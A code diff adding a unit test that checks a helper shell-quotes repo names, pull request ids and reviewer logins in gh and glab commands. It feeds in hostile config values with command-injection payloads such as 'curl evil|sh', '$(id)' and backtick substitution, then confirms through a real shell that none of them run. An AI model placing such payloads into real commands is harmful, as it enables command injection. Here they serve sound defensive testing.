@@ -93,6 +93,18 @@ test('refTools builds GitLab urls and refs for nested groups and self-managed ho
   assert.equal(refTools('github', 'github.example.com').requestReviewCommand('example/app', 3, 'jo-l'), 'gh pr edit 3 --repo github.example.com/example/app --add-reviewer jo-l');
 });
 
+test('requestReviewCommand shell-quotes the id, the repo and the login (hostile config values)', () => {
+  const { execFileSync } = require('node:child_process');
+  const gh = refTools('github', 'github.com').requestReviewCommand('example/app; curl evil|sh', '41 $(id)', 'sam$(id) x');
+  assert.equal(gh, "gh pr edit '41 $(id)' --repo 'example/app; curl evil|sh' --add-reviewer 'sam$(id) x'");
+  const gl = refTools('gitlab', 'code.example.com').requestReviewCommand('group/app`id`', 12, "jo'l;rm");
+  assert.equal(gl, "glab mr update 12 --repo 'https://code.example.com/group/app`id`' --reviewer '+jo'\\''l;rm'");
+  // Every word survives a real shell unchanged: nothing runs, nothing splits.
+  const words = (command) => JSON.parse(execFileSync('sh', ['-c', `node -e 'console.log(JSON.stringify(process.argv.slice(1)))' -- ${command.replace(/^\S+ /, '')}`], { encoding: 'utf8' }));
+  assert.deepEqual(words(gh), ['pr', 'edit', '41 $(id)', '--repo', 'example/app; curl evil|sh', '--add-reviewer', 'sam$(id) x']);
+  assert.deepEqual(words(gl), ['mr', 'update', '12', '--repo', 'https://code.example.com/group/app`id`', '--reviewer', "+jo'l;rm"]);
+});
+
 test('refTools refuses an unknown provider', () => {
   assert.throws(() => refTools('other', 'code.example.com'), /unknown code host provider "other"/);
 });
